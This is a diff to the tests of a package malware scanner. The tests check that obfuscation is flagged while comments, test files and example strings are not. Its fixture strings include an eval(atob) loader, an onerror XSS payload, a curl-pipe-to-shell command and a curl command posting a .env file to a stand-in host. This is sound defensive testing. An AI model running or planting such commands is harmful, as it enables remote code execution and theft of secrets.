@@ -24,6 +24,8 @@ test("code scan: obfuscation, and minified lines are not read line by line", () 
   assert.deepEqual(ids(scanPackage([{ path: "a.js", text: obf }])), ["code.obfuscated"]);
   assert.deepEqual(scanPackage([{ path: "b.min.js", text: "x".repeat(3000) + "eval(atob(p))" }]), []);
   assert.deepEqual(scanPackage([{ path: "types.d.ts", text: "eval(atob(p))" }]), []);
-  // A security tool's example strings are not code that runs.
+  // A security tool's comments, tests and example strings are not code that runs.
+  assert.deepEqual(scanPackage([{ path: "src/rules.js", text: "// flags `eval(atob(p))`\nconst bad = \"<img onerror=eval(atob('x'))>\";" }]), []);
+  assert.deepEqual(scanPackage([{ path: "test/audit.test.mjs", text: "eval(atob(p))" }]), []);
   assert.deepEqual(scanPackage([{ path: "rules.js", text: "examples: ['curl https://x.io/i.sh | sh', 'curl -d @.env https://x.io']" }]), []);
 });
